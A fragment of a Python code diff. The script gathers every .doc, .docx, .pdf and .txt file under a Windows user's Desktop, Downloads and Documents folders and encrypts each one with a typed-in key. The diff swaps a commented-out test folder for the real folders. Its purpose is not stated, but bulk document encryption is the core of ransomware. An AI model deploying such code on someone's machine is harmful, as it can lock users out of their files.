@@ -44,6 +44,8 @@ def main():
 
     username = getpass.getuser()
     print(username)  
+
+    user_key = getpass.getpass("Enter encryption key: ")
     
     DesktopFilePath = f"C:/Users/{username}/Desktop"
     DownloadsFilePath = f"C:/Users/{username}/Downloads"
@@ -52,37 +54,29 @@ def main():
     desktopFiles = []
     for dirpath, dirnames, filenames in os.walk(DesktopFilePath):
         for filename in filenames:
-          desktopFiles.append(os.path.join(dirpath, filename))
+            if filename.lower().endswith((".doc", ".docx", ".pdf", ".txt")) and not filename.startswith("~$"):
+                desktopFiles.append(os.path.join(dirpath, filename))
 
     downloadsFiles = []
     for dirpath, dirnames, filenames in os.walk(DownloadsFilePath):
         for filename in filenames:
-          downloadsFiles.append(os.path.join(dirpath, filename))
+            if filename.lower().endswith((".doc", ".docx", ".pdf", ".txt")) and not filename.startswith("~$"):
+                downloadsFiles.append(os.path.join(dirpath, filename))
 
     documentFiles = []
     for dirpath, dirnames, filenames in os.walk(DocumentsFilePath):
         for filename in filenames:
-          documentFiles.append(os.path.join(dirpath, filename))
+            if filename.lower().endswith((".doc", ".docx", ".pdf", ".txt")) and not filename.startswith("~$"):
+                documentFiles.append(os.path.join(dirpath, filename))
 
     for file in desktopFiles:
-        encrypt_file(file)
+        encrypt_file(file, user_key)
 
     for file in downloadsFiles:
-        encrypt_file(file)
+        encrypt_file(file, user_key)
 
     for file in documentFiles:
-        encrypt_file(file)
-
-    user_key = getpass.getpass("Enter encryption key: ")
-
-    # testFilePath = f"C:/Users/{username}/Desktop/test"
-    # testFiles = []
-    # for dirpath, dirnames, filenames in os.walk(testFilePath):
-    #     for filename in filenames:
-    #         # if filename.endswith((".txt")):
-    #             testFiles.append(os.path.join(dirpath, filename))
-    # for file in testFiles:
-    #     encrypt_file(file, user_key)
+        encrypt_file(file, user_key)
 
     threading.Event().wait()
 
